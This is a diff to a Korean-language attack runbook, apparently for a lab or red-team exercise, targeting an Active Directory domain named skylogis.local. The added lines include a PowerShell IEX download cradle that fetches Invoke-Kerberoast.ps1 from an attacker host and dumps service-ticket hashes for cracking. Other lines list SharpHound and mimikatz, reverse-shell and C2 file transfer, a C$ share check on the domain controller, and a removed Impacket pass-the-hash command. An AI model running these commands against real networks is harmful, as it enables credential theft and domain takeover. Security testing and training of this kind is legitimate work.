@@ -7,7 +7,7 @@
 ```bash
 # 도구 준비 (SKY-PC01에 전송할 것들)
 ls /opt/skylogis-attack-tools/
-# → SharpHound.exe, Rubeus.exe, mimikatz.exe
+# → SharpHound.exe, mimikatz.exe
 # 리버스셸 또는 C2 HTTP로 PC에 전송
 ```
 
@@ -54,8 +54,9 @@ bloodhound
 ## STEP 3 — Kerberoasting (SKY-PC01 리버스셸)
 
 ```
-# A3-03: Rubeus로 TGS 요청
-.\Rubeus.exe kerberoast /format:hashcat /outfile:C:\Users\Public\tgs.txt
+# A3-03: Invoke-Kerberoast로 TGS 요청 (PowerShell, IEX 다운로드 크래들)
+IEX (New-Object Net.WebClient).DownloadString('http://10.30.10.20:8888/Invoke-Kerberoast.ps1')
+Invoke-Kerberoast -OutputFormat Hashcat | Select-Object -ExpandProperty Hash | Out-File C:\Users\Public\tgs.txt
 ```
 
 ```
@@ -125,13 +126,6 @@ PtH 세션에서 DC 접근 확인:
 # DC 접근 테스트
 dir \\SKY-DC01\C$
 whoami
-```
-
-**또는 Kali Impacket (SOCKS 프록시 경유):**
-
-```bash
-proxychains impacket-wmiexec \
-  -hashes :<해시> skylogis.local/svc_backup@10.20.30.10
 ```
 
 ---
